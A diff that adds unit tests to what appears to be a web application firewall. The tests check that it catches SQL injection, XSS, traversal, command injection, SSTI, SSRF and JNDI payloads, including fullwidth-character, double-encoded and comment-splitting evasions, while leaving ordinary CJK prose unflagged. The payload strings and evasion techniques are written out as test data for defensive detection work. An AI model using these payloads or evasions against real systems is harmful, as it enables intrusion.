@@ -2189,6 +2189,55 @@ class Evasions(unittest.TestCase):
             for q in queries:
                 self.assertIn(label, self.hits(q), q)
 
+    def test_a_comment_opened_in_one_parameter_hides_nothing_of_another(self):
+        union = "id=1+union/**/select/**/null,null"
+        for q in ("a=/*&" + union, "/*=1&" + union, "a=/*&b=/*!&" + union, "a=/*&" + union + "&z=*/",
+                  "a=x*/&" + union + "&z=/*", "a=%2F%2A&" + union, "a=/*&id=1/*x/*y*/union/*z*/select+1,2"):
+            self.assertIn("payload:sqli", self.hits(q), q)
+        self.assertIn("payload:sqli", self.hits(union, path="/item/*"))
+        self.assertIn("payload:xss", self.hits("q=/*%3Cscript%3Ealert(1)%3C/script%3E"))     # no comment to a browser
+        # nor does a payload hide by running from one parameter into the next, for an app that joins them
+        for q in ("id=1+union/*&id=*/select+null,null", "a=1+union/*&b=*/select+null,null"):
+            self.assertIn("payload:sqli", self.hits(q), q)
+        for q in ("from=/*&glob=/usr/**/lib/**&to=*/", "a=/*&q=union/**/members&b=select+*/", "a=union/*&b=select+a+seat",
+                  "css=a{/*+union+*/}&note=/*&q=select+a+colour"):
+            self.assertEqual(self.hits(q, path="/search"), [], q)
+
+    def test_a_payload_in_fullwidth_characters(self):
+        """The variants skills/homoglyph/scripts/homoglyph.py writes with its
+        fullwidth policy: every character changed, or one of them. An app that
+        brings text to one form reads them as the payload."""
+        wide = lambda text: "".join(chr(ord(c) + 0xFEE0) if "!" <= c <= "~" else c for c in text)
+        q = lambda text: "q=" + urllib.parse.quote(text)
+        for label, payload in (("sqli", "1 union select null,null"), ("sqli", "1' or '1'='1"),
+                               ("sqli", "1/**/union/**/select/**/1,2"), ("sqli", "1 and sleep(5)"),
+                               ("xss", "<script>alert(1)</script>"), ("xss", "<img src=x onerror=alert(1)>"),
+                               ("traversal", "../../../etc/passwd"), ("cmdi", "x; cat /etc/hosts"), ("cmdi", "$(id)"),
+                               ("ssti", "{{7*7}}"), ("ssrf-metadata", "http://169.254.169.254/latest")):
+            self.assertIn("payload:" + label, self.hits(q(payload)), payload)
+            self.assertIn("payload:" + label, self.hits(q(wide(payload))), wide(payload))
+            self.assertIn("payload:" + label, self.hits(q(wide(payload).replace(" ", "\u3000"))), payload)
+        for label, payload in (("sqli", "1' or '1'='1"), ("xss", "<script>alert(1)</script>")):
+            for i, c in enumerate(payload):
+                if c not in " !(),:;?~":            # one of these alone is how prose is typed
+                    one = payload[:i] + wide(c) + payload[i + 1:]
+                    self.assertIn("payload:" + label, self.hits(q(one)), one)
+        # a comment in one parameter hides nothing here either, and the characters may come double-encoded
+        self.assertIn("payload:sqli", self.hits(q(wide("/*")) + "&id=" + urllib.parse.quote(wide("1 union/**/select/**/1,2"))))
+        self.assertIn("payload:xss", self.hits("q=" + urllib.parse.quote(urllib.parse.quote(wide("<script>alert(1)</script>")))))
+        self.assertIn("payload:traversal", self.hits("", path="/files/" + wide("../../../") + "x"))
+        # and changed characters inside a payload do not hide the rest of it
+        self.assertIn("payload:sqli", self.hits(q("1' or 'a\uff02'='a\uff02")))
+
+    def test_fullwidth_punctuation_in_prose_is_not_a_payload(self):
+        for text in ("\u5148\u505c\u6b62\u670d\u52a1\uff1bcurl http://localhost/health \u8fd4\u56de 502",
+                     "java sleep\uff081000\uff09\u548c wait\uff08\uff09\u6709\u4ec0\u4e48\u533a\u522b\uff1f",
+                     "\uff11\uff0e\u5b89\u88c5\uff1bls -la \u770b\u770b\uff08\u7b2c\uff12\u6b65\uff09",
+                     "\u6771\u4eac\u90fd\u5343\u4ee3\u7530\u533a\uff11\uff0d\uff12\uff0d\uff13\u3000\uff21\uff22\uff23\u30d3\u30eb\uff15\uff26",
+                     "\u4fa1\u683c\uff1d\uff11\uff10\uff10\uff10\u5186\uff08\u7a0e\u8fbc\uff09", "\uff31\uff06\uff21", "\uff33\uff31\uff2c\u5165\u9580",
+                     "\u300cunion\u300d\uff1aselect \uff08\u540d\uff09", "\u5168\uff5cid\uff5c\u540d\u524d"):
+            self.assertEqual(self.hits("q=" + urllib.parse.quote_plus(text), path="/search"), [], text)
+
     def test_callback_markers_are_found_anywhere_in_the_headers(self):
         jndi = "${jndi:ldap://c9abc.oast.fun/a}"
         for name, extra in {"cookie": {"Cookie": "sid=abc123; theme=" + jndi},
@@ -2579,6 +2628,23 @@ class Cost(unittest.TestCase):
                      "192.0.2.95", "GET", "/", "", dict(BROWSER, Host="shop.example", Referer="https://" + "a." * 4000))}
         for name, fn in cases.items():
             self.assertLess(self.timed(fn), self.BUDGET, name)
+
+    def test_hostile_bodies_are_read_in_linear_time(self):
+        s, _ = shield(mode="monitor", inspect_body=True, inspect_body_limit=65536, encoding_probes=True)
+        form, js, multi = "application/x-www-form-urlencoded", "application/json", "multipart/form-data; boundary=B"
+        every = "x=1'+or+'1'%3d'1&y=<script>a()</script>&z=../../../etc&w=;cat+/x&v={{7*7}}&u=${jndi:a}"
+        cases = [(form, "", "a&", ""), (form, "", "%27&", ""), (form, "", "a=1&", every), (form, "m=", "' or ", ""),
+                 (js, "", '{"a":', ""), (js, "", "[", ""), (js, "", '"a",', ""), (js, '"', "\\u0027", ""),
+                 (js, '"', "\\", ""), (multi, "--B\nA: b", "\n c", "\n\n1"), (multi, "", "\n--B\n\n", ""),
+                 (multi, "", "\n--B\nContent-Disposition: form-data; name=a\n\n1", ""),
+                 (js + ";" * 60000 + "a=b", "", "{}", ""), (js + ';a="' + "\\" * 60000, "", "{}", ""),
+                 (js, '"', "\\\\", ""), (js, "", '"b","a",', ""), (multi, "", "\ncontent-disposition ", ""),
+                 (multi, "", "\nContent-Disposition:" + " " * 99, ""), (js + "; charset =" * 5000, "", "{}", ""),
+                 (js + " " * 60000 + "x", "", "{}", ""), (form + "; charset=utf-16", "", "a&", "")]
+        for kind, lead, atom, tail in cases:
+            body = (lead + atom * ((65536 - len(lead) - len(tail)) // len(atom)) + tail).encode()
+            took = self.timed(lambda: s.check("192.0.2.99", "POST", "/", "", dict(BROWSER, **{"Content-Type": kind}), body))
+            self.assertLess(took, 2 * self.BUDGET, (kind[:60], lead, atom))
 
     def test_a_track_stays_small_however_it_is_filled(self):
         # Whoever holds a /48 can make max_tracks of these, so each must stay
